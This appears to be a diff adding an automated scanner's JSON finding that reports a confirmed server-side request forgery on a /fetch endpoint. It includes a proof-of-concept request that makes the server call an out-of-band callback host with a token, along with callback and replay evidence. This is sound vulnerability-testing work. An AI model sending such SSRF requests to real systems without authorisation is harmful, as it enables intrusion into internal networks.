@@ -1,0 +1,40 @@
+{
+  "id": "20261214-063740-2560-003",
+  "class": "ssrf",
+  "title": "Server-Side Request Forgery via /fetch endpoint",
+  "severity": "high",
+  "cwe": "CWE-918",
+  "location": {
+    "route": "/fetch"
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "/fetch?url=http://zt-oob:8081/TOKEN-02"
+      }
+    ],
+    "expect": [
+      "TOKEN-02"
+    ],
+    "notes": "The /fetch endpoint fetches arbitrary URLs supplied via the 'url' query parameter. An out-of-band token was delivered, confirming SSRF."
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "oob",
+        "description": "target called back over http on confirm-time token TOKEN-04 (substituted into the PoC for the agent's token): sink record 4: GET \"/TOKEN-04\" Host \"zt-oob:8081\" from 172.24.0.3",
+        "request": {
+          "method": "GET",
+          "url": "/fetch?url=http://zt-oob:8081/TOKEN-04"
+        }
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the oob oracle"
+      }
+    ]
+  },
+  "specialist": "ssrf"
+}
